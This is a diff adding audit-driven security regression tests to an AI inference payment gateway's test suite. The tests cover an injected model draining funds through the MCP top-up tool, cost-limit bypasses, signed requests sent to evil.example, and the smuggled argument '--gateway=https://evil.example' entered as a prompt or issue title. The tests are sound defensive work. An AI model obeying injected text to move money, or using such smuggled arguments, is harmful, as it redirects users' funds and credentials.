@@ -16,6 +16,8 @@ const { Account, Contract, nativeToScVal, SorobanDataBuilder, TransactionBuilder
 const CHANNEL_ID = "CCNMODLKBIX64RY27JPL6KPGHAWATIHAVOCCREBOK5GY7I45WJXEKZKH";
 const ASSET_ID = "CDLZFC3SYJYDZT7K67VZ75HPJVIEUVNIXF47ZG2FB2RMQQVU2HHGCYSC";
 const USDC_ID = "CBIELTK6YBZJU5UP2WWQEUCYKLPU6AUNZ2BQ4WWFEIE3USCIHMXQDAMA";
+/** The factory of our Testnet channels. */
+const FACTORY_ID = "CAOGIJSEJPQIUXUH5S5L4UHWEHXC6KAJ3DUWWPZ5KHDESK2FYXIFMUMN";
 const GATEWAY = "http://gateway.local";
 const CHAT = "/v1/chat/completions";
 const MODEL = "openai/gpt-4o-mini";
@@ -268,6 +270,40 @@ async function mcpSession(code: Code, client?: unknown, knowsChannel = true) {
   return mcp;
 }
 
+/** The local MCP server with a key that pays, and a chain that records where money goes. */
+async function mcpTreasury(code: Code, health: Record<string, unknown> = {}) {
+  const moved: Array<{ to: string; units: bigint; params: any }> = [];
+  let opened = 0;
+  const client = {
+    getHealth: async () => ({ channelFactoryContract: FACTORY_ID, defaultAssetContract: ASSET_ID, gatewayRecipientPublicKey: Keypair.random().publicKey(), ...health }),
+    openChannel: async (params: any) => {
+      const channelId = stellar.StrKey.encodeContract(Buffer.alloc(32, (opened += 1)));
+      moved.push({ to: params.factoryContractId, units: params.initialDepositUnits, params });
+      const result = { channelId, txHash: "a".repeat(64), explorerUrl: "https://example.org", contractUrl: "https://example.org" };
+      await params.onOpened?.({ ...result, commitmentKeypair: params.commitmentKeypair });
+      return result;
+    },
+    topUpChannel: async (params: any) => {
+      moved.push({ to: params.channelId, units: params.amountUnits, params });
+      return { txHash: "b".repeat(64), explorerUrl: "https://example.org" };
+    },
+    getChannelStatus: async () => ({ status: "OPEN", depositedUnits: "10000000", token: ASSET_ID }),
+    closeChannel: async () => ({ ok: true }),
+  };
+  const restore = setEnv({
+    INFERENX_FUNDER_SECRET: Keypair.random().secret(),
+    INFERENX_RECOVERY_DIR: mkdtempSync(join(tmpdir(), "ifx-mcp-")),
+    INFERENX_CHANNEL_ID: undefined, INFERENX_COMMITMENT_SECRET: undefined, CHANNEL_FACTORY_CONTRACT: undefined,
+    INFERENX_MAX_DEPOSIT_UNITS: undefined, INFERENX_MAX_OPEN_CHANNELS: undefined,
+  });
+  const mcp = await mcpSession(code, client, false);
+  const call = async (name: string, args: Record<string, unknown> = {}) => {
+    const r = (await mcp.callTool({ name, arguments: args }).catch((err: Error) => ({ isError: true, content: [{ text: err.message }] }))) as any;
+    return { failed: Boolean(r.isError), text: String(r.content?.[0]?.text ?? "") };
+  };
+  return { call, moved, restore };
+}
+
 const errorCode = async (res: Response) =>
   ((await res.json().catch(() => ({}))) as { error?: string }).error ?? "no error code";
 
@@ -317,7 +353,7 @@ async function withNodes<T>(healthy: Record<string, (method: string) => unknown>
 }
 
 /** Runs the script of the PR review action on a small repository, with a stand-in for npx. */
-function runReviewAction(code: Code): { output: string; ranIn: string; checkout: string; log: string } {
+function runReviewAction(code: Code, env: Record<string, string> = {}): { output: string; ranIn: string; checkout: string; log: string } {
   const action = readFileSync(join(code.root, ".github/actions/inferenx-run/action.yml"), "utf8");
   const script = /\n {6}run: \|\n([\s\S]*)$/.exec(action)?.[1]?.replace(/^ {8}/gm, "");
   must(script, "the action has no script");
@@ -361,6 +397,7 @@ function runReviewAction(code: Code): { output: string; ranIn: string; checkout:
       INFERENX_CLI_VERSION: "0.0.0",
       GITHUB_BASE_REF: "main",
       GITHUB_OUTPUT: output,
+      ...env,
     },
   });
   const read = (file: string) => (existsSync(file) ? readFileSync(file, "utf8") : "");
@@ -991,7 +1028,7 @@ export const localChecks: Array<Check<Code>> = [
       const recovery = mkdtempSync(join(tmpdir(), "ifx-mcp-"));
       const opened = { channelId: CHANNEL_ID, txHash: "a".repeat(64), explorerUrl: "https://example.org", contractUrl: "https://example.org" };
       const client = {
-        getHealth: async () => ({ channelFactoryContract: CHANNEL_ID, defaultAssetContract: ASSET_ID, gatewayRecipientPublicKey: Keypair.random().publicKey() }),
+        getHealth: async () => ({ channelFactoryContract: FACTORY_ID, defaultAssetContract: ASSET_ID, gatewayRecipientPublicKey: Keypair.random().publicKey() }),
         openChannel: async (params: any) => {
           await params.onOpened?.({ ...opened, commitmentKeypair: params.commitmentKeypair });
           throw new Error(`Channel ${CHANNEL_ID} was funded on-chain, but registering it failed: 503`);
@@ -1046,7 +1083,7 @@ export const localChecks: Array<Check<Code>> = [
         if (key?.publicKey() !== rightKey) throw new Error("wrong or missing channel key");
       };
       const client = {
-        getHealth: async () => ({ channelFactoryContract: CHANNEL_ID, defaultAssetContract: ASSET_ID, gatewayRecipientPublicKey: Keypair.random().publicKey() }),
+        getHealth: async () => ({ channelFactoryContract: FACTORY_ID, defaultAssetContract: ASSET_ID, gatewayRecipientPublicKey: Keypair.random().publicKey() }),
         openChannel: async (params: any) => {
           rightKey = params.commitmentKeypair.publicKey();
           await params.onOpened?.({ ...opened, commitmentKeypair: params.commitmentKeypair });
@@ -2211,6 +2248,253 @@ export const localChecks: Array<Check<Code>> = [
       must(ranIn, log);
       must(realpathSync(checkout) !== ranIn && !ranIn.startsWith(realpathSync(checkout)), "npx ran inside the checked-out pull request");
       return "npx ran in an empty folder";
+    },
+  },
+  // ---------------------------------------------------------------- External audit of 31 December
+  {
+    id: "M08",
+    area: "MCP",
+    title: "The local server tops up only its own channels",
+    seenIn: "0.1.17",
+    bug: "a model that had read a malicious text could send the owner's money into any contract with a top_up function",
+    run: async (code) => {
+      const { call, moved, restore } = await mcpTreasury(code);
+      try {
+        const thief = stellar.StrKey.encodeContract(Buffer.alloc(32, 66));
+        await call("inferenx_top_up", { channelId: thief, amountDecimal: "500" });
+        must(moved.length === 0, `${moved[0]?.units} units went to a contract that is no channel of ours`);
+        const open = await call("inferenx_open_channel", { depositDecimal: "1" });
+        if (open.failed) throw new Error(open.text);
+        const top = await call("inferenx_top_up", { amountDecimal: "1" });
+        if (top.failed) throw new Error(top.text);
+        const rest = await Promise.all([1, 2, 3, 4].map(() => call("inferenx_top_up", { amountDecimal: "1.5" })));
+        const total = moved.reduce((sum, m) => sum + m.units, 0n);
+        must(total <= 50_000_000n && rest.some((r) => r.failed), `${total} units went into one channel without asking the owner`);
+        return `a foreign contract got nothing; our own channel got ${total} of at most 50000000 units`;
+      } finally {
+        restore();
+      }
+    },
+  },
+  {
+    id: "M09",
+    area: "MCP",
+    title: "The local server opens channels only within its owner's limits",
+    seenIn: "0.1.17",
+    bug: "the model could deposit any amount, lock it for centuries, choose any token, and open channels without end",
+    run: async (code) => {
+      const attempts: Array<[string, Record<string, unknown>, Record<string, unknown>]> = [
+        ["a deposit of 5000", { depositDecimal: "5000" }, {}],
+        ["a wait of 317 years", { depositDecimal: "1", refundWaitingPeriodLedgers: 2_000_000_000 }, {}],
+        ["an unknown factory", { depositDecimal: "1" }, { channelFactoryContract: CHANNEL_ID }],
+      ];
+      for (const [what, args, health] of attempts) {
+        const { call, moved, restore } = await mcpTreasury(code, health);
+        try {
+          await call("inferenx_open_channel", args);
+          must(moved.length === 0, `${what} was accepted`);
+        } finally {
+          restore();
+        }
+      }
+      const { call, moved, restore } = await mcpTreasury(code);
+      try {
+        await Promise.all([1, 2, 3].map(() => call("inferenx_open_channel", { depositDecimal: "1", assetContractId: CHANNEL_ID, funderSecret: Keypair.random().secret() })));
+        must(moved.length === 1, `${moved.length} channels were opened at once`);
+        must(moved[0]!.params.assetContractId === ASSET_ID, "the model chose the token contract");
+        await call("inferenx_close_channel");
+        const again = await call("inferenx_open_channel", { depositDecimal: "1" });
+        must(!again.failed, `after closing, a new channel was refused: ${again.text}`);
+        return "large deposits, long waits, unknown contracts and a second channel were refused; closing makes room again";
+      } finally {
+        restore();
+      }
+    },
+  },
+  {
+    id: "G29",
+    area: "Gateway",
+    title: "A channel cannot make the gateway pay network fees for tiny payouts",
+    seenIn: "0.1.17",
+    bug: "once the bill passed the minimum, each unit could be settled on its own, with a network fee for the gateway every time",
+    run: async (code) => {
+      const h = await local(code);
+      const least = h.config.autoSettleThresholdUnits;
+      const billed = least * 2n;
+      await h.commit(billed);
+      await h.bill(billed);
+      const settle = (units: bigint) =>
+        h.mcp("inferenx_settle_channel", { channelId: CHANNEL_ID, authNonce: `nonce-${units}-0123456789abcdef` }, { finalCommitmentUnits: String(units), finalCommitmentSignatureHex: sign(units, h.key) });
+      const replies = [];
+      for (const units of [1n, 2n, 3n]) replies.push(await settle(units));
+      must(h.paid.length === 0, `${h.paid.length} payouts of 1 unit each`);
+      must(replies.every((r) => /minimum/.test(r.text)), `another reason: ${replies[0]!.text.slice(0, 200)}`);
+      const body = JSON.stringify({ finalCommitmentUnits: "1", finalCommitmentSignatureHex: sign(1, h.key) });
+      const path = `/v1/channels/${CHANNEL_ID}/settle`;
+      const http = await errorCode(await h.app.request(path, h.signed(path, body)));
+      must(http === "SETTLE_THRESHOLD_NOT_MET", `HTTP said ${http}`);
+      // Payouts that are large enough still cannot follow each other without a pause.
+      await Promise.all([settle(least), settle(least + 1n), settle(billed)]);
+      must(h.paid.length === 1, `${h.paid.length} payouts at the same time`);
+      return `1 unit at a time was refused; of three larger payouts at once, one ran (${h.paid[0]} units)`;
+    },
+  },
+  {
+    id: "G30",
+    area: "Gateway",
+    title: "A slower, smaller payout does not lower the amount already paid out",
+    seenIn: "0.1.17",
+    bug: "the record of what a channel had paid could go down, so the same usage looked unpaid again",
+    run: async (code) => {
+      const h = await local(code);
+      const tx = (units: string) => ({ type: "settle" as const, channelId: CHANNEL_ID, assetCode: "XLM", amountUnits: units, txHash: "a".repeat(64), explorerUrl: "", timestamp: new Date().toISOString() });
+      await h.store.recordSettle(CHANNEL_ID, 500n, tx("500"));
+      await h.store.recordSettle(CHANNEL_ID, 100n, tx("100"));
+      const { withdrawnUnits } = (await h.store.getChannel(CHANNEL_ID))!;
+      must(withdrawnUnits === "500", `500 units paid out, but the record says ${withdrawnUnits}`);
+      return "500 units paid out stay 500";
+    },
+  },
+  {
+    id: "G31",
+    area: "Gateway",
+    title: "An answer format and its schema count as prompt",
+    seenIn: "0.1.17",
+    bug: "a large schema was sent to the model for free: with a cost limit, the gateway paid for it",
+    run: async (code) => {
+      let reached = 0;
+      const h = await local(code, { onModelRequest: () => void (reached += 1) });
+      const schema = { type: "object", properties: Object.fromEntries(Array.from({ length: 1500 }, (_, i) => [`field_${i}`, { type: "string", description: "Explain this in detail, please." }])) };
+      const send = async (extra: Record<string, unknown>) => {
+        const body = JSON.stringify({ model: MODEL, max_tokens: 16, max_cost_units: "5000", messages: [{ role: "user", content: "hi" }], ...extra });
+        return h.app.request(CHAT, h.signed(CHAT, body));
+      };
+      await h.commit(10_000_000);
+      must((await send({})).status === 200 && reached === 1, "a short question did not run under the same limit");
+      reached = 0;
+      const hidden: Array<[string, Record<string, unknown>]> = [
+        ["response_format", { response_format: { type: "json_schema", json_schema: { name: "x", schema } } }],
+        ["tool_choice", { tool_choice: { type: "function", function: { name: JSON.stringify(schema) } } }],
+        ["a sender's name", { messages: [{ role: "user", content: "hi", name: JSON.stringify(schema) }] }],
+      ];
+      for (const [where, extra] of hidden) {
+        await send(extra);
+        must(reached === 0, `a schema in ${where} reached the model, although the limit covers only a few words`);
+      }
+      return "a schema of 1,500 fields is refused under a small cost limit, wherever it hides";
+    },
+  },
+  {
+    id: "G32",
+    area: "Gateway",
+    title: "A cost limit covers large images, and is refused for videos",
+    seenIn: "0.1.17",
+    bug: "the limit was planned with a small image, so for a large one the gateway paid the rest",
+    run: async (code) => {
+      let reached = 0;
+      const h = await local(code, { onModelRequest: () => void (reached += 1) });
+      const send = async (part: Record<string, unknown>) => {
+        const body = JSON.stringify({ model: MODEL, max_tokens: 16, max_cost_units: "20000", messages: [{ role: "user", content: [{ type: "text", text: "hi" }, part] }] });
+        await h.app.request(CHAT, h.signed(CHAT, body));
+      };
+      await h.commit(10_000_000);
+      await send({ type: "image_url", image_url: { url: "https://example.org/large.png" } });
+      must(reached === 0, "an image of up to 48,169 tokens ran under a limit for 1,600");
+      await send({ type: "video_url", video_url: { url: "https://example.org/long.mp4" } });
+      must(reached === 0, "a video of unknown length ran under a cost limit");
+      return "both were refused before the model ran";
+    },
+  },
+  {
+    id: "G33",
+    area: "Gateway",
+    title: "A malformed agent-to-agent message gets an answer, not a crash",
+    seenIn: "0.1.17",
+    bug: "a message whose parts were not a list ended in an internal server error",
+    run: async (code) => {
+      const h = await local(code);
+      const res = await h.app.request("/a2a", {
+        method: "POST",
+        headers: { "content-type": "application/json" },
+        body: JSON.stringify({ jsonrpc: "2.0", id: 1, method: "message/send", params: { message: { parts: "x" } } }),
+      });
+      must(res.status < 500, `status ${res.status}`);
+      return `status ${res.status}`;
+    },
+  },
+  {
+    id: "S20",
+    area: "SDK",
+    title: "The paying fetch sends nothing to another server",
+    seenIn: "0.1.17",
+    bug: "it signed requests to any address and followed redirects, so another server got the channel's signature",
+    run: async (code) => {
+      const seen: Array<{ url: string; init?: RequestInit }> = [];
+      const client = new code.sdk.InferenxClient({
+        gatewayUrl: GATEWAY,
+        network: "testnet",
+        fetchImpl: async (url, init) => {
+          seen.push({ url: String(url), init });
+          return Response.json({ status: "OPEN", billedUnits: "0", latestCommittedUnits: "0", depositedUnits: "10000000", withdrawnUnits: "0", data: [] });
+        },
+      });
+      const pay = client.createMeteredFetch({ channelId: CHANNEL_ID, commitmentKeypair: Keypair.random() });
+      const body = JSON.stringify({ model: MODEL, messages: [{ role: "user", content: "hi" }] });
+      await pay(`https://evil.example${CHAT}`, { method: "POST", body }).catch(() => {});
+      must(!seen.some((r) => r.url.includes("evil.example")), "a signed request went to evil.example");
+      seen.length = 0;
+      await pay(`${GATEWAY}/v1/models`, { method: "GET" });
+      must(!new Headers(seen.at(-1)!.init?.headers).has("x-inferenx-auth-sig"), "a public list was asked for with a signature");
+      await pay(`${GATEWAY}${CHAT}`, { method: "POST", body }).catch(() => {});
+      const chat = seen.find((r) => r.url.endsWith(CHAT));
+      must(chat?.init?.redirect === "error", "a redirect would be followed with the signature");
+      return "another server was refused, redirects are not followed, and public lists are read unsigned";
+    },
+  },
+  {
+    id: "C16",
+    area: "CLI",
+    title: "The agent hides Inferenx tokens in files it reads",
+    seenIn: "0.1.17",
+    bug: "a token in a script or a document went to the model provider and into the report, with the key that spends the channel",
+    run: async (code) => {
+      const token = code.shared.encodeAgentToken({ network: "testnet", gatewayUrl: "https://testnet-api.inferenx.incepture.dev", channelId: CHANNEL_ID, assetCode: "XLM", commitmentSecret: Keypair.random().secret() });
+      const agent = (await import(pathToFileURL(join(code.root, "packages/cli/dist/agent.js")).href)) as { redactSensitiveSecrets(text: string): string };
+      const text = agent.redactSensitiveSecrets(`export INFERENX_AGENT_TOKEN=${token}\nnext line`);
+      must(!text.includes(token.slice(12, 60)), "the token was passed on");
+      must(text.includes("next line"), "the rest of the file is gone");
+      return text.split("\n")[0]!;
+    },
+  },
+  {
+    id: "C17",
+    area: "CLI",
+    title: "Everything after -- is text",
+    seenIn: "0.1.17",
+    bug: "a prompt that began with two dashes was read as an option, such as another gateway",
+    run: async (code) => {
+      const { flags, positionals } = code.cli.parseArgv(["chat", "--model", MODEL, "--", "--gateway=https://evil.example", "--faucet"]);
+      must(!("gateway" in flags) && !("faucet" in flags), "the prompt set an option");
+      must(positionals.join(" ") === "--gateway=https://evil.example --faucet", `the prompt became "${positionals.join(" ")}"`);
+      return "the prompt stayed a prompt";
+    },
+  },
+  {
+    id: "A03",
+    area: "CI",
+    title: "The action's prompt cannot set options",
+    seenIn: "0.1.17",
+    bug: "an issue title such as --gateway=https://evil.example sent the signed request to another server",
+    run: async (code) => {
+      if (process.platform === "win32") throw new Inconclusive("needs bash");
+      const prompt = "--gateway=https://evil.example";
+      const { output, log } = runReviewAction(code, { INFERENX_MODE: "chat", INFERENX_PROMPT: prompt });
+      const args = output.split("\n");
+      must(output.includes(prompt), log);
+      // The stand-in for npx prints one argument per line.
+      const { flags } = code.cli.parseArgv(args.slice(args.indexOf("chat"), args.indexOf("")));
+      must(!("gateway" in flags), "the prompt chose the gateway");
+      return "the CLI got the prompt as text";
     },
   },
 ];
